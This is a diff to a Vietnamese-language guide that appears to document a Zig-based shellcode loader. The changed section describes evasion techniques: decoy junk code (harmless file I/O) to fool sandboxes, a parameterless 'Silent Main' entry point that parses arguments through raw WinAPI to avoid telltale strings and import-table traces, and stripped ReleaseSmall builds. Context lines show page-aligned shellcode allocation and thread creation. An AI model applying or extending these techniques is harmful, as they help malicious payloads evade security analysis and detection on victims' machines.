@@ -63,17 +63,22 @@ const page_size: usize = 0x1000;
 const alloc_size = (sc_len + page_size - 1) & ~(page_size - 1);
 ```
 
-### 4. Decoy Logic & Arena Management (Juicy Main)
-Trong Zig 0.16.0, ta sử dụng pattern **Juicy Main** để quản lý bộ nhớ sạch sẽ và đánh lừa Sandbox:
-- **Arena Allocator**: Sử dụng `init.arena.allocator()` để cấp phát cho các tác vụ khởi tạo và tham số dòng lệnh. Toàn bộ vùng nhớ này sẽ tự động được dọn dẹp khi thoát, tránh dấu vết rò rỉ (memory leak).
-- **Junk Code**: Thực hiện các thao tác file I/O và xử lý chuỗi vô hại (`initAppConfig`) để ngụy trang hành vi.
+### 4. Decoy Logic & Silent Main Pattern (New Standard)
+Trong Zig 0.16.0, ta chuyển từ pattern **Juicy Main** sang **Silent Main** để loại bỏ các chuỗi (strings) rác từ `std.process.Init` và `ntdll.dll`:
+
+- **Silent Main**: Sử dụng entry point không tham số `pub fn main() void`.
+- **Manual Resource Management**: Tự khởi tạo `ArenaAllocator` và parse command line qua raw Windows API (`GetCommandLineW`, `CommandLineToArgvW`).
+- **Junk Code**: Thực hiện các thao tác file I/O bằng WinAPI thuần (`CreateFileW`, `WriteFile`) thay vì `std.Io`.
 
 ```zig
-pub fn main(init: std.process.Init) !void {
-    const arena = init.arena.allocator();
-    // Chạy decoy logic và xử lý tham số dòng lệnh bằng arena
-    _ = initAppConfig(arena, init.io);
-    const args = try init.minimal.args.toSlice(arena);
+pub fn main() void {
+    var arena_impl = std.heap.ArenaAllocator.init(std.heap.page_allocator);
+    defer arena_impl.deinit();
+    const arena = arena_impl.allocator();
+    
+    // Parse arguments thủ công để tránh IAT/String leaks
+    const cmd_line = GetCommandLineW();
+    // ... logic decoy
 }
 ```
 
@@ -96,6 +101,5 @@ if (thread_handle) |h| {
 }
 ```
 
-
 ---
-*Ghi chú: Luôn biên dịch với cờ **-O ReleaseSmall**.*
+*Ghi chú: Luôn biên dịch với cờ **-O ReleaseSmall** và **-fstrip**.*
